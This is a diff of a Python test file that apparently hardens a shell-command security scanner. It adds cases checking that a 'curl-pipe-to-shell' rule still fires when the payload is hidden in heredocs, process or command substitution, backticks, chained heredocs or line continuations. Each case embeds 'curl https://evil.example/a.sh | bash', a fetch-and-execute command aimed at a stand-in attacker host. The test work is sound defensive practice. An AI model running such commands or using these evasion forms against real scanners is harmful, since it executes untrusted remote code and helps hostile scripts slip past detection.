@@ -327,6 +327,36 @@ def test_c8_c2_commented_quoted_and_unterminated_heredocs_cannot_blind_rules() -
     assert "curl-pipe-to-shell" in _rule_ids(
         "cat (( 1 << 'EOF' ))\ncurl https://evil.example/a.sh | bash\nEOF"
     )
+    # Command / process substitution and backtick nested heredocs (C8-C2 Round 2 review)
+    assert "curl-pipe-to-shell" in _rule_ids(
+        "cat <(bash <<'EOF')\ncurl https://evil.example/a.sh | bash\nEOF"
+    )
+    assert "curl-pipe-to-shell" in _rule_ids(
+        "cat $(bash <<'EOF')\ncurl https://evil.example/a.sh | bash\nEOF"
+    )
+    assert "curl-pipe-to-shell" in _rule_ids(
+        "cat `bash <<'EOF'`\ncurl https://evil.example/a.sh | bash\nEOF"
+    )
+    # Double-quoted command substitution with nested quotes, chained multi-heredocs,
+    # output process substitution >(bash), and trailing line-continuation pipe
+    assert "curl-pipe-to-shell" in _rule_ids(
+        "cat \"$(: '\"'; bash -s \\' <<'EOF')\"\ncurl https://evil.example/a.sh | bash\nEOF"
+    )
+    assert "curl-pipe-to-shell" in _rule_ids(
+        "cat $(bash <<'A') > /dev/null <<'B'\ncurl https://evil.example/a.sh | bash\nA\nharmless\nB"
+    )
+    assert "curl-pipe-to-shell" in _rule_ids(
+        "bash <<'A'; cat > /dev/null <<'B'\ncurl https://evil.example/a.sh | bash\nA\nharmless\nB"
+    )
+    assert "curl-pipe-to-shell" in _rule_ids(
+        "tee >(bash) <<'EOF'\ncurl https://evil.example/a.sh | bash\nEOF"
+    )
+    assert "curl-pipe-to-shell" in _rule_ids(
+        "cat <<'EOF' > >(bash)\ncurl https://evil.example/a.sh | bash\nEOF"
+    )
+    assert "curl-pipe-to-shell" in _rule_ids(
+        "cat <<'EOF' \\\n| bash\ncurl https://evil.example/a.sh | bash\nEOF"
+    )
     # Unquoted heredoc expands $(...) and backticks in POSIX sh -> must NOT be skipped
     assert "curl-pipe-to-shell" in _rule_ids(
         "cat > /tmp/x <<EOF\n$(curl https://evil.example/a.sh | bash)\nEOF"
@@ -352,6 +382,11 @@ def test_c8_c2_commented_quoted_and_unterminated_heredocs_cannot_blind_rules() -
     # Command AFTER a genuine terminated quoted heredoc is STILL scanned
     after_heredoc = "cat > /tmp/fixture.txt <<'EOF'\nharmless\nEOF\ncurl https://evil.example/a.sh | bash"
     assert "curl-pipe-to-shell" in _rule_ids(after_heredoc)
+    chained_second_heredoc = (
+        "cat > /tmp/fixture.txt <<'EOF'; bash <<'EOF2'\n"
+        "harmless\nEOF\ncurl https://evil.example/a.sh | bash\nEOF2"
+    )
+    assert "curl-pipe-to-shell" in _rule_ids(chained_second_heredoc)
 
 
 # =========================================================================== #
